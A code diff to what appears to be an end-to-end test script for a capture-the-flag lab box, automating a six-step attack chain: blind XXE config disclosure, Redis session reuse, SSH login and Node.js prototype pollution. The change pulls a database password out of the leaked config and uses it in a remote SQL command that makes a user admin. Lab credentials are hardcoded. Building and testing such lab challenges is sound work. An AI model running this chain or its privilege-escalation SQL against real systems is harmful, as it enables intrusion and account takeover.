@@ -27,7 +27,6 @@ CALLBACK_PORT = 8001
 EXPECTED_WEB = os.environ["EXPECTED_WEB_FLAG"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
-DB_PASSWORD = os.environ.get("DB_PASSWORD", "Str0ngP4ssw0rdB*12@1")
 REDIS_PASSWORD = os.environ.get("REDIS_PASSWORD", "COLLECTR3D1SPASS")
 
 
@@ -318,10 +317,10 @@ def get_victor_ssh(key_path: str, session_id: str) -> None:
     check(user_flag == EXPECTED_USER, "Victor reads the fixed User Flag")
 
 
-def exploit_node_prototype_pollution(key_path: str, api_user: str, api_password: str) -> None:
+def exploit_node_prototype_pollution(key_path: str, api_user: str, api_password: str, db_password: str) -> None:
     sql = "UPDATE users SET role='admin' WHERE username='" + api_user + "'"
     remote = (
-        "MYSQL_PWD=" + shlex.quote(DB_PASSWORD)
+        "MYSQL_PWD=" + shlex.quote(db_password)
         + " mariadb --protocol=tcp -h127.0.0.1 -uwebapp_user pollution_api -e "
         + shlex.quote(sql)
     )
@@ -414,7 +413,10 @@ def main() -> None:
         api_user, api_password = register_internal_api_user(account)
 
         print("[2/6] Blind XXE and source disclosure", flush=True)
-        trigger_xxe(account, server)
+        disclosed_config = trigger_xxe(account, server)
+        db_match = re.search(r"COLLECT_DB_PASS\\s*=\\s*['\\\"]([^'\\\"]+)['\\\"]", disclosed_config)
+        check(db_match is not None, "XXE-disclosed configuration contains the database credential")
+        db_password = db_match.group(1)
 
         print("[3/6] Redis-backed session manipulation", flush=True)
         session_id = reuse_redis_session(account)
@@ -424,7 +426,7 @@ def main() -> None:
         get_victor_ssh(key_path, session_id)
 
         print("[5/6] Node.js prototype pollution", flush=True)
-        exploit_node_prototype_pollution(key_path, api_user, api_password)
+        exploit_node_prototype_pollution(key_path, api_user, api_password, db_password)
 
         print("[6/6] Full-chain acceptance", flush=True)
         print("Pollution complete player-path E2E: PASS", flush=True)
